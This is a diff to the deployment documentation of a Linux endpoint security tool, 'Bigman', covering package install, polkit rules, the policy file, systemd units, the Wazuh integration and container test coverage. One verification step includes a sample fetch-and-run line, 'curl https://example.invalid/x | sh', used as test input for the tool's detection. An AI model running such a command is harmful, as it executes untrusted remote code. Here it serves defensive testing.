@@ -16,7 +16,7 @@ It does not give you a server, a console, agent enrolment or remote control. The
 
 ## Rolling Bigman out
 
-In this order, as root on each laptop. Every step is a plain command, so whatever configuration management you use can run it; none needs a desktop session.
+One procedure, in this order: steps 1 to 5 as root on each laptop (each is a plain command, so whatever configuration management you use can run it, and none needs a desktop session), step 6 on the manager of your log collector, step 7 on a laptop and centrally.
 
 ### 1. Install the package
 
@@ -35,15 +35,20 @@ Installing changes nothing for anyone at login. Besides the programs, the packag
 | File | What it is |
 |---|---|
 | `/usr/lib/systemd/user/bigmand.service` | `bigmand` for whichever account logs in, running `/usr/bin/bigmand` with its default data folder |
-| `/usr/lib/systemd/user/bigman-update.timer`, `bigman-update.service` | The daily private ClamAV signature download (`bigman update`); skipped on a computer without `/usr/bin/freshclam` |
-| `/usr/lib/systemd/user-preset/90-bigman.preset` | Says `disable` for both, so applying presets turns nothing on unless a preset of yours says otherwise (step 3) |
+| `/usr/lib/systemd/user/bigman-update.timer`, `bigman-update.service` | A daily fallback for the ClamAV signature download (`bigman update --scheduled`). `bigmand` owns that schedule and downloads once a day while it runs; the timer downloads only on a day it did not, and only when `checks.update_signatures` allows it. Skipped on a computer without `/usr/bin/freshclam` |
+| `/usr/lib/systemd/user-preset/90-bigman.preset` | Says `disable` for both, so applying presets turns nothing on unless a preset of yours says otherwise (step 4) |
 | `/usr/lib/systemd/system/bigman-canary-helper.service` | The optional root service for canary reader identification ([canaries.md](canaries.md#reader-identification-optional-needs-root)) |
+| `/usr/libexec/bigman/bigman-admin`, `/usr/share/polkit-1/actions/org.bigman.admin.policy` | The administrator entry point every change made as root goes through, and its polkit actions, one per operation ([What an administrator approves](#what-an-administrator-approves)) |
 | `/usr/share/doc/bigman/policy.example.toml` | Every policy key, commented |
-| `/usr/share/doc/bigman/bigman-app-autostart.desktop` | An example autostart entry for the tray icon (step 4) |
+| `/usr/share/doc/bigman/bigman-app-autostart.desktop` | An example autostart entry for the tray icon (step 5) |
 
 No package creates `/etc/bigman`, an autostart entry or a link that enables a unit.
 
-### 2. Place the policy
+### 2. Optional: decide which root changes employees may ask for
+
+Each change Bigman can make as root is its own polkit action, `org.bigman.admin.*`, and every one asks for an administrator's password by default. To forbid some (turning the firewall off, reopening ports) or let others through without a password, place a rule in `/etc/polkit-1/rules.d/` before employees use Bigman; [Allowing and forbidding operations](#allowing-and-forbidding-operations) has the action IDs and an example. The preview an employee sees, and the change that runs, are fixed by the program, so a rule only decides whether it may run.
+
+### 3. Place the policy
 
 Check the file in your repository, then install it owned by root, mode 0644 (see [The policy file](#the-policy-file) below):
 
@@ -59,11 +64,13 @@ To change it later, write a new file next to it and rename it into place, so `bi
 install -o root -g root -m 0644 policy.toml /etc/bigman/.policy.toml.new && mv /etc/bigman/.policy.toml.new /etc/bigman/policy.toml
 ```
 
-### 3. Start bigmand at every login
+Lock what must not change, for example every automatic check, including the daily malware signature download (`checks.update_signatures`, which also governs the daily timer of step 4). Turning export on in the policy sends records without the employee confirming a preview; that is an open owner decision (see [Open decisions](#open-decisions)).
+
+### 4. Start bigmand at every login
 
 ```sh
 systemctl --global enable bigmand.service
-systemctl --global enable bigman-update.timer      # optional: the daily signature download, where ClamAV is installed
+systemctl --global enable bigman-update.timer      # optional: the fallback signature download for days bigmand did not run
 ```
 
 This is the same on Debian, Ubuntu, Fedora and Arch. `--global` links the packaged unit from `/etc/systemd/user/default.target.wants/`, the configuration every account's user service manager reads, "for all future logins of all users" ([systemctl(1)](https://www.freedesktop.org/software/systemd/man/latest/systemctl.html); Arch documents the same command in [systemd/User](https://wiki.archlinux.org/title/Systemd/User)). It takes effect at each account's next login. To start it now for accounts that are logged in:
@@ -90,10 +97,10 @@ Turning it off for everyone is `systemctl --global disable bigmand.service bigma
 There is one `bigmand.service` per account, whoever turned it on, and one `bigmand`: a second one for the same account exits at once with "Another bigmand is already answering", whether the app or a unit started it.
 
 - **A unit of the employee's own wins.** systemd reads `~/.config/systemd/user` before `/etc/systemd/user` and `/usr/lib/systemd/user` ([systemd.unit(5)](https://www.freedesktop.org/software/systemd/man/latest/systemd.unit.html)), so a `bigmand.service` there runs instead of the packaged one, still once. Setup writes one only for a Bigman that is not the package's (a copy under `~/.local`) or for a separate data folder (`--state`); with the package it turns on the packaged units instead.
-- **Setup › Background services says who starts it**: "An administrator starts background checks … for every account on this computer when it logs in" when your link is there, with the daily download if you enabled that too. Install services there adds the employee's own link to the same units and turns on the daily download for them; Remove takes away only theirs. Your link is not theirs to remove: they can still stop `bigmand` (Setup › Background checks, which you see as a `stopped` record and then missing heartbeats) or mask the unit with `systemctl --user mask bigmand.service`, which you see as missing heartbeats.
+- **Setup says who starts it**, under Bigman's readiness › Bigman starts when you log in: "Your organization's administrator starts background checks … for every account on this computer when it logs in" when your link is there, shown as a state with no button. Where nobody turned it on, Install services adds the employee's own link to the same units, with the daily fallback timer; Remove takes away only theirs. Your link is not theirs to remove: they can still stop `bigmand` (Setup › Background checks, which you see as a `stopped` record and then missing heartbeats) or mask the unit with `systemctl --user mask bigmand.service`, which you see as missing heartbeats.
 - **After an upgrade from an earlier Bigman**, an employee who installed the background services before has units of their own in `~/.config/systemd/user`. They keep working (they run `/usr/bin/bigmand`); Setup says they are used instead of the packaged ones, and Install again replaces them with the packaged units. Units written by earlier versions set `NoNewPrivileges=true`, under which `pkexec` refuses to run, so the changes Bigman asks an administrator to approve (installing a tool, turning reader identification on) failed while `bigmand` had been started at login; Install again fixes that too.
 
-### 4. Optional: the tray icon at login
+### 5. Optional: the tray icon at login
 
 ```sh
 install -D -m 0644 /usr/share/doc/bigman/bigman-app-autostart.desktop /etc/xdg/autostart/bigman-app.desktop
@@ -101,11 +108,11 @@ install -D -m 0644 /usr/share/doc/bigman/bigman-app-autostart.desktop /etc/xdg/a
 
 The entry runs `bigman-app --background`, which puts Bigman's icon in the tray without opening a window, on desktops that show tray icons. An employee turns it off from their desktop's startup-applications settings, which put a file of the same name with `Hidden=true` in `~/.config/autostart` ([XDG autostart](https://specifications.freedesktop.org/autostart-spec/latest/)). The app is a client only: `bigmand` runs whether or not it starts.
 
-### 5. Install the Wazuh pack
+### 6. Install the Wazuh pack
 
-On the manager and in each agent's configuration, as [integrations/wazuh/README.md](../integrations/wazuh/README.md) describes: rules, the agent's journald filter on `_EXE=/usr/bin/bigmand`, and the missing-heartbeat check.
+On the manager and in each agent's configuration, as [integrations/wazuh/README.md](../integrations/wazuh/README.md) describes: the rules, the agent's journald filter on `_EXE=/usr/bin/bigmand` (merged with any journald block the agent already has), and the missing-heartbeat check. If you deployed a policy file in step 3, also install `bigman_site_policy.xml` and set your policy's SHA-256 in it, so a laptop that is not managed, or runs another policy, raises an alert. The rules include `item_closed` and `item_reopened`: what an employee dealt with in Bigman (marked as known, marked as reviewed, took back), the same list the employee sees under Protect › Decisions.
 
-### 6. Confirm on a laptop
+### 7. Confirm on a laptop
 
 As the employee, in their session:
 
@@ -117,7 +124,7 @@ bigman export status                        # exit 0: each sink you set is on an
 
 As root, without the employee: `systemctl --user -M USER@ status bigmand.service`, and `journalctl _EXE=/usr/bin/bigmand _UID=UID -o cat | tail -1` for the newest record.
 
-Centrally, within one heartbeat interval: a heartbeat from the laptop with `managed: true` and `policy_sha256` equal to `sha256sum policy.toml` of the file you deployed, and no `policy_unknown` or `policy_invalid`. From then on, alert on the signals in [Seeing a laptop that went quiet or was turned down](#seeing-a-laptop-that-went-quiet-or-was-turned-down), above all a missing heartbeat.
+Centrally, within one heartbeat interval: a heartbeat from the laptop with `managed: true` and `policy_sha256` equal to `sha256sum policy.toml` of the file you deployed, no `policy_unknown` or `policy_invalid`, and `checks` showing what you locked (`update_signatures` among them). From then on, alert on the signals in [Seeing a laptop that went quiet or was turned down](#seeing-a-laptop-that-went-quiet-or-was-turned-down), above all a missing heartbeat.
 
 ### Upgrading
 
@@ -133,17 +140,26 @@ Removing turns both user units off for every account (`systemctl --global disabl
 
 ### Checked in containers, and what needs a real computer
 
-`scripts/test-root-paths.sh` runs every step above as real root on Debian 12, Ubuntu 22.04 and 24.04, Fedora 44 and Arch, each in a container with systemd, a journal, a login through logind and no network ([releasing.md](releasing.md#building-packages-locally)): install, upgrade from an older Bigman, `systemctl --global enable` and a preset, a login starting `bigmand` from `/usr/bin` as that account, the policy file and each way it is refused, the journal and file sinks, removal leaving nothing behind, the receipt hook in real apt, dnf and pacman transactions, and the canary helper. A container cannot show the following; on a computer with the package installed, check them like this:
+This is the one list of what was checked as real root and what still needs a real computer. Two container tests run the package's root side; both use rootless Podman with systemd as PID 1 and change nothing on the host ([releasing.md](releasing.md#building-packages-locally), [development.md](development.md)):
+
+- `scripts/test-root-paths.sh DIST` installs the built packages on Debian 12, Ubuntu 22.04 and 24.04, Fedora 44 and Arch, with a journal, a login through logind and no network, and runs every step above: install, upgrade from an older Bigman (with `--old`), `systemctl --global enable` and a preset, a login starting `bigmand` from `/usr/bin` as that account, a change made as root from that `bigmand` through `/usr/libexec/bigman/bigman-admin`, approved with polkit's text agent, the policy file and each way it is refused, the journal sink (trusted fields, a forged entry, size and rate limits) and the file sink, the receipt hook in real apt, dnf and pacman transactions, the canary helper, and removal leaving no file named bigman behind.
+- `tests/admin_containers.py` runs every `bigman-admin` operation as root on Fedora 44, Debian trixie and Arch: the system before and after, that the run did exactly the steps the explanation reported, each undo and refusal, which polkit action and message pkexec shows to an ordinary user with polkit's text agent, a wrong password, the generic fallback, systemd's own prompt for Start it again, and `bigman harden` previewing and applying through pkexec.
+
+A container cannot show the following. On a computer with the package installed, check them like this:
 
 | What | How to check on a computer |
 |---|---|
 | A login through the display manager starts `bigmand` (the containers log in with `machinectl shell`) | After `systemctl --global enable bigmand.service`, log out and in on the desktop; `systemctl --user status bigmand.service` shows it running `/usr/bin/bigmand` |
-| polkit's password dialog for a change `bigmand` asks for while a unit started it (the containers have no polkit agent; there, `pkexec` was only seen to get past the setuid check) | In that session: `systemd-run --user --wait --pipe pkexec /usr/bin/true` shows the desktop's password dialog; then Setup › Optional tools › install one |
-| The tray icon at login (step 4) | Install the autostart entry, log out and in; `pgrep -a bigman-app` shows `bigman-app --background` and the icon is in the tray |
+| The desktop's graphical polkit dialog for a change `bigmand` asks for, with the operation's message (the containers answer polkit's text agent) | In Setup, install an optional tool; the dialog says "Bigman asks to install … from this computer's configured package repositories" and names `org.bigman.admin.tool-install.TOOL` under its details; `journalctl -u polkit -n 5` shows the action |
+| An imitation of the password dialog drawn by a program running as the employee is not something any test can rule out | Type an administrator password only into a session you trust ([What remains](#what-remains)) |
+| Your own polkit rules for `org.bigman.admin.*` (step 2) | As the employee, ask for an operation your rule forbids (for example Hardening › the firewall); Bigman says approval was not given, and `journalctl -u polkit -n 5` names the action |
+| The tray icon at login (step 5) | Install the autostart entry, log out and in; `pgrep -a bigman-app` shows `bigman-app --background` and the icon is in the tray |
 | Reader identification: the process that read a decoy | `sudo systemctl enable --now bigman-canary-helper.service`, then `bigman canary arm --session-only`, read the decoy with `cat`, and `bigman canary log ID` names `cat` and its PID |
 | The helper's `PrivateNetwork=yes`, which systemd could not set up in a container | `sudo nsenter -t "$(systemctl show -p MainPID --value bigman-canary-helper)" -n ip -brief link` lists only `lo` |
 | The journal sink's sealed-memfd path for an entry too large for one datagram. Records are at most 60,000 bytes, under the default socket buffer, so it is used only where `net.core.wmem_max` is set very low; it is not namespaced, so a container cannot lower it | `sudo sysctl -w net.core.wmem_max=4096`, `systemctl --user restart bigmand`, save a script with a line over 8 KiB that `bigman` flags (for example `curl https://example.invalid/x \| sh` followed by 9,000 characters) into Downloads, and check `journalctl _EXE=/usr/bin/bigmand -o cat -n 1 \| wc -c` is over 8,192; then set `net.core.wmem_max` back |
 | SELinux or AppArmor enforcing (the containers ran without labels) | After the steps above, `sudo ausearch -m avc -ts today \| grep -i bigman` (Fedora) or `journalctl -k \| grep -i 'apparmor.*bigman'` (Ubuntu) finds nothing |
+| The daily signature download with real ClamAV and network (the containers have neither) | With ClamAV installed and `bigmand` running, `bigman update --scheduled` the next day says nothing was downloaded if `bigmand` already did; `ls -l ~/.local/share/bigman/signatures` shows one download a day |
+| The Wazuh pack against your manager (its own test runs a real manager and agent in Podman) | `integrations/wazuh/test/run.py`, then on your manager `/var/ossec/bin/wazuh-logtest` with a line from `journalctl _EXE=/usr/bin/bigmand -o cat -n 1` |
 
 ## What an administrator approves
 
